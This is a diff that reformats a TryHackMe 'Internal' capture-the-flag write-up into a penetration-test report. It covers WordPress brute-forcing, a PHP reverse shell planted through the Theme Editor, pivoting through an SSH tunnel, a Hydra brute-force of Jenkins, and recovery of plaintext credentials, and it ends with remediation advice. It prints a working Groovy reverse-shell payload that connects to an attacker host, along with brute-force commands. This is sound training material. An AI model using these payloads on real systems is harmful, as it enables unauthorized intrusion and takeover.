@@ -1,149 +1,193 @@
+# 🛡️ TryHackMe: Internal — Penetration Testing Write-Up
 
+![Platform](https://shields.io)
+![Difficulty](https://shields.io)
+![Category](https://shields.io)
+![Status](https://shields.io)
 
-TryHackMe: Internal — Penetration Testing Walkthrough
+---
 
+## 📋 Executive Summary
 
+This report documents a black-box penetration test conducted against the **Internal** virtual environment (`internal.thm`). The objective was to identify security weaknesses across external, web application, and internal network surfaces, demonstrate impact by capturing `user.txt` and `root.txt`, and provide actionable remediation steps.
 
+### Key Attack Path
+1. **Web Enumeration:** Discovered a hidden WordPress installation under `/blog`.
+2. **Initial Foothold:** Brute-forced the WordPress `admin` account and injected a PHP reverse shell via the Theme Editor.
+3. **Lateral Movement:** Located plaintext user credentials in `/opt/wp-save.txt` to pivot to the `aubreanna` user.
+4. **Internal Pivoting:** Discovered an internal Jenkins instance (`172.17.0.2:8080`) and exposed it via SSH local port forwarding.
+5. **Privilege Escalation:** Brute-forced the Jenkins login, executed a Groovy reverse shell inside the Docker container, and extracted host `root` credentials from `/opt/note.txt`.
 
-📋 Executive Summary
+---
 
-Internal is a hard-difficulty penetration testing challenge on TryHackMe designed to simulate a real-world corporate assessment. The engagement involves external reconnaissance, web application enumeration, exploiting a vulnerable WordPress instance, horizontal privilege escalation via plaintext credentials, internal network pivoting via SSH port forwarding, and vertical privilege escalation through an internal Jenkins Docker container to achieve full root compromise.
+## 🎯 Scope & Rules of Engagement
 
-🛠️ Tools & Techniques Used
+* **Target Domain:** `internal.thm`
+* **Assessment Type:** Black-Box Penetration Test
+* **Primary Objectives:** Capture `user.txt` and `root.txt`
+* **Host Configuration:**
+  ```bash
+  echo "<TARGET_IP> internal.thm" | sudo tee -a /etc/hosts
+  ```
 
-• Reconnaissance & Scanning: Nmap, Gobuster
-• CMS Enumeration & Exploitation: WPScan, PHP Reverse Shell
-• Pivoting & Tunneling: SSH Local Port Forwarding
-• Brute-Forcing: Hydra / Burp Suite Intruder
-• Post-Exploitation: LinPEAS, Groovy Script Console
+---
 
-🔍 Phase 1: Reconnaissance & Enumeration
+## 🔍 1. Reconnaissance & Enumeration
 
+### Port Scanning
+An initial Nmap scan was performed to identify open ports and running services:
 
-1.1 Host Configuration
+```bash
+nmap -sC -sV -oN nmap_initial.txt internal.thm
+```
 
-Added the target IP address to /etc/hosts for easier domain resolution:
-bash
-echo "<TARGET_IP> internal.thm" | sudo tee -a /etc/hosts
-সতর্ক হয়ে কোড ব্যবহার করুন।
+| Port | State | Service | Version |
+| :--- | :--- | :--- | :--- |
+| `22/tcp` | Open | SSH | OpenSSH 7.6p1 Ubuntu |
+| `80/tcp` | Open | HTTP | Apache httpd 2.4.29 |
 
-1.2 Nmap Scan
+### Web Directory Enumeration
+Navigating to `http://internal.thm` displayed the default Apache2 Ubuntu page. Directory fuzzing with `gobuster` revealed hidden paths:
 
-Performed a comprehensive TCP port scan to identify exposed services and versions:
-bash
-nmap -sC -sV -oN nmap_scan.txt internal.thm
-সতর্ক হয়ে কোড ব্যবহার করুন।
-Key Findings:
+```bash
+gobuster dir -u http://internal.thm -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x php,html,txt
+```
 
-Port	State	Service	Version
-22/tcp
-	Open	SSH	OpenSSH 7.6p1 Ubuntu
-80/tcp
-	Open	HTTP	Apache httpd 2.4.29
+* **`/blog`** — WordPress CMS installation
+* **`/phpmyadmin`** — phpMyAdmin login portal
 
-(Add screenshot: ![Nmap Scan](PoC/01_nmap.png))
+![Directory Enumeration](PoC/01-gobuster-enum.png)
 
-1.3 Directory Enumeration
+---
 
-Navigating to http://internal.thm revealed the default Apache2 Ubuntu page. Running gobuster uncovered hidden directories:
-bash
-gobuster dir -u http://internal.thm -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -o gobuster.txt
-সতর্ক হয়ে কোড ব্যবহার করুন।
-Discovered Directories:
-• /blog (WordPress Installation)
-• /phpmyadmin (Database Management Interface)
+## 🌐 2. Web Application Exploitation (Initial Foothold)
 
-🌐 Phase 2: Web Exploitation (WordPress)
+### WordPress User & Password Enumeration
+Using `wpscan` against `http://internal.thm/blog`, the valid username `admin` was identified, followed by a dictionary attack using `rockyou.txt`:
 
-
-2.1 User Enumeration & Brute-Force
-
-Using WPScan against /blog identified a valid username (admin):
-bash
-wpscan --url http://internal.thm/blog --enumerate u
-সতর্ক হয়ে কোড ব্যবহার করুন।
-With the username confirmed, a password brute-force attack was executed using rockyou.txt:
-bash
+```bash
+wpscan --url http://internal.thm/blog -e u
 wpscan --url http://internal.thm/blog -U admin -P /usr/share/wordlists/rockyou.txt
-সতর্ক হয়ে কোড ব্যবহার করুন।
-• Credentials Discovered: admin : <REDACTED_PASSWORD>
-(Add screenshot: ![WPScan Brute Force](PoC/02_wpscan.png))
+```
 
-2.2 Foothold (www-data)
+* **Discovered Credentials:** `admin : <REDACTED_PASSWORD>`
 
-1. Logged into the WordPress admin dashboard at http://internal.thm/blog/wp-admin.
-2. Navigated to Appearance > Theme Editor and selected the 404.php template under the active theme.
-3. Replaced the template contents with a standard PentestMonkey PHP Reverse Shell configured with the attacker IP and listening port.
-4. Started a Netcat listener (nc -lvnp 4444) and triggered the payload by visiting http://internal.thm/blog/wp-content/themes/twentyseventeen/404.php.
-Result: Obtained an interactive shell as www-data.
+### Reverse Shell via Theme Editor
+1. Authenticated to `http://internal.thm`.
+2. Navigated to **Appearance > Theme Editor** and selected the active theme's `404.php` template.
+3. Replaced the template contents with a PHP reverse shell pointing to the attacker IP on port `4444`.
+4. Started a Netcat listener (`nc -lvnp 4444`) and triggered the payload by visiting `http://internal.thm`.
 
-📈 Phase 3: Horizontal Privilege Escalation (user.txt)
+![WordPress Reverse Shell](PoC/02-wp-reverse-shell.png)
 
+Shell access was obtained as `www-data`, and the shell was stabilized using Python:
 
-3.1 Local Enumeration
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+```
 
-While enumerating sensitive system directories (/opt, /var/www, /home), an interesting file was discovered in /opt:
-bash
+---
+
+## 🔄 3. Lateral Movement (`www-data` ➔ `aubreanna`)
+
+During manual filesystem enumeration, a leftover text file was found inside `/opt`:
+
+```bash
 cat /opt/wp-save.txt
-সতর্ক হয়ে কোড ব্যবহার করুন।
-The file contained plaintext SSH credentials for a local user named aubreanna:
-• Username: aubreanna
-• Password: <REDACTED_PASSWORD>
+```
 
-3.2 User Access
+* **Discovered Credentials:** `aubreanna : <REDACTED_PASSWORD>`
 
-Connected via SSH using the discovered credentials:
-bash
+Using these credentials, an SSH session was established as `aubreanna`, granting access to the first flag:
+
+```bash
 ssh aubreanna@internal.thm
-সতর্ক হয়ে কোড ব্যবহার করুন।
-Navigated to /home/aubreanna and retrieved the first flag:
-bash
-cat user.txt
-সতর্ক হয়ে কোড ব্যবহার করুন।
-(Add screenshot: ![User Flag](PoC/03_user_flag.png))
+cat ~/user.txt
+```
 
-🔀 Phase 4: Pivoting & Vertical Privilege Escalation (root.txt)
+* **User Flag:** `THM{<REDACTED>}`
 
+![User Flag](PoC/03-user-flag.png)
 
-4.1 Internal Service Discovery
+---
 
-Further enumeration inside aubreanna's home directory revealed jenkins.txt, indicating an internal Jenkins instance running on a Docker container at 172.17.0.2:8080.
+## 🚇 4. Internal Enumeration & Pivoting
 
-4.2 SSH Local Port Forwarding
+Checking network interfaces and active connections revealed an internal Docker subnet (`172.17.0.0/16`) with an internal service listening on `172.17.0.2:8080`:
 
-To access the internal Jenkins web interface from the attacker machine, an SSH tunnel was established:
-bash
+```bash
+ip a
+ss -tulpn
+```
+
+To interact with the internal web service from the attacker machine, an SSH local port forward was created:
+
+```bash
 ssh -L 8080:172.17.0.2:8080 aubreanna@internal.thm
-সতর্ক হয়ে কোড ব্যবহার করুন।
-The Jenkins login portal was now accessible via http://localhost:8080.
+```
 
-4.3 Jenkins Exploitation
+Navigating to `http://127.0.0.1:8080` in a local browser revealed a **Jenkins** login dashboard.
 
-1. Brute-forced the admin account on the Jenkins login page using Hydra with rockyou.txt.
-2. Logged into the Jenkins dashboard and navigated to Manage Jenkins > Script Console.
-3. Executed a Groovy reverse shell payload to gain access to the underlying Docker container:
-groovy
+![Jenkins Dashboard](PoC/04-jenkins-tunnel.png)
+
+---
+
+## 🚀 5. Privilege Escalation (Container ➔ Host `root`)
+
+### Jenkins Exploitation
+1. Brute-forced the Jenkins `admin` login using `hydra` / Burp Suite Intruder with `rockyou.txt`:
+   ```bash
+   hydra -l admin -P /usr/share/wordlists/rockyou.txt 127.0.0.1 -s 8080 http-post-form "/j_acegi_security_check:j_username=^USER^&j_password=^PASS^:Invalid username or password"
+   ```
+   * **Discovered Credentials:** `admin : <REDACTED_PASSWORD>`
+2. Navigated to **Manage Jenkins > Script Console** (`/script`).
+3. Executed a Groovy reverse shell payload to gain access to the Jenkins Docker container:
+
+```groovy
 String host="<ATTACKER_IP>";
 int port=5555;
 String cmd="/bin/bash";
 Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
-সতর্ক হয়ে কোড ব্যবহার করুন।
+```
 
-4.4 Root Compromise
+### Host Root Compromise
+Enumerating `/opt` inside the Jenkins container uncovered another plaintext credential file:
 
-Inside the Jenkins container, enumerating /opt revealed another credential file (/opt/note.txt) containing the host's root password.
-Switched to the root user on the main host machine via SSH:
-bash
+```bash
+cat /opt/note.txt
+```
+
+* **Discovered Credentials:** `root : <REDACTED_PASSWORD>`
+
+Using the recovered password, an SSH connection was established directly to the host as `root`:
+
+```bash
 ssh root@internal.thm
 cat /root/root.txt
-সতর্ক হয়ে কোড ব্যবহার করুন।
-(Add screenshot: ![Root Flag](PoC/04_root_flag.png))
+```
 
-🛡️ Remediation & Security Recommendations
+* **Root Flag:** `THM{<REDACTED>}`
 
-1. Enforce Strong Password Policies: Replace weak administrative passwords on both WordPress and Jenkins with complex, unique credentials and enable Multi-Factor Authentication (MFA).
-2. Disable Theme/Plugin File Editing: Set define('DISALLOW_FILE_EDIT', true); inside wp-config.php to prevent remote code execution via the WordPress dashboard.
-3. Eliminate Plaintext Credentials: Remove sensitive credential backups (/opt/wp-save.txt and /opt/note.txt) from the filesystem and utilize secure secrets management.
-4. Restrict Internal Network Access: Implement strict firewall rules and network segmentation to limit unauthorized container-to-host lateral movement.
+![Root Flag](PoC/05-root-flag.png)
 
-⚠️ Disclaimer
+---
+
+## 🛠️ Remediation Recommendations
+
+| Vulnerability | Risk Level | Remediation |
+| :--- | :--- | :--- |
+| **Weak Credentials & No Brute-Force Protection** | High | Enforce strong password policies across WordPress and Jenkins. Implement rate-limiting, account lockout mechanisms, or multi-factor authentication (MFA). |
+| **WordPress Theme Editor Enabled** | Medium | Disable file editing within the WordPress dashboard by adding `define('DISALLOW_FILE_EDIT', true);` to `wp-config.php`. |
+| **Plaintext Credentials Stored on Disk** | Critical | Remove sensitive files (`/opt/wp-save.txt`, `/opt/note.txt`) immediately. Use a dedicated secrets manager or environment variables with restricted permissions. |
+| **Over-Privileged SSH Access** | High | Disable direct `root` login over SSH (`PermitRootLogin no` in `/etc/ssh/sshd_config`) and enforce key-based authentication. |
+
+---
+
+## 🧰 Tools Used
+
+* **Nmap** — Network and service discovery
+* **Gobuster** — Web directory brute-forcing
+* **WPScan** — WordPress vulnerability and credential enumeration
+* **Hydra** — HTTP form brute-forcing
+* **SSH** — Local port forwarding and remote access
+* **Netcat** — Reverse shell listener
